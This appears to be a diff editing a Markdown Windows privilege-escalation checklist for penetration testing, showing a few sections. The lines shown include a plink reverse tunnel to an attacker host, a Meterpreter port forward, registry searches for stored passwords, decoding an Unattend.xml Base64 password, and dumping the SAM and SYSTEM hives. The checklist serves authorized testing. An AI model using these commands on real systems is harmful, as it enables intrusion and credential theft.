@@ -1,6 +1,5 @@
 # Windows PrivEsc Checklist
 
-
 ## Identity and Host
 
 ```powershell
@@ -68,7 +67,6 @@ Common options include WinPEAS, PowerUp, and Seatbelt. Treat automated output as
 * Prefer a reversible test.
 * Clean up uploaded binaries and configuration changes where authorized.
 
-
 ## LOLBAS & Resources
 
 - **LOLBAS**: <https://lolbas-project.github.io/>
@@ -119,10 +117,12 @@ netsh firewall show config
 ### Port Forwarding (Internal-Only Services)
 
 ```cmd
-# plink
 plink.exe -l root -pw <PASSWORD> <ATTACKER_IP> -R 8080:127.0.0.1:8080
+```
 
-# Meterpreter
+In Meterpreter:
+
+```text
 portfwd add -l 3306 -p 3306 -r <TARGET_IP>
 ```
 
@@ -155,7 +155,7 @@ reg query HKCU /f password /t REG_SZ /s
 Decode Base64 password from `Unattend.xml`:
 
 ```powershell
-$password = 'QWRtaW5AMTIz'
+$password = '<BASE64_PASSWORD>'
 [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($password))
 runas.exe /user:administrator cmd
 ```
@@ -208,8 +208,8 @@ If `whoami /priv` shows `SeBackupPrivilege`:
 ### Local `reg save` (Elevated Prompt)
 
 ```cmd
-reg save HKLM\SAM C:\Users\<USER>\Desktop\sam.save
-reg save HKLM\SYSTEM C:\Users\<USER>\Desktop\system.save
+reg save HKLM\SAM C:\Users\<USERNAME>\Desktop\sam.save
+reg save HKLM\SYSTEM C:\Users\<USERNAME>\Desktop\system.save
 ```
 
 ### Remote `impacket-reg` + `impacket-smbserver`
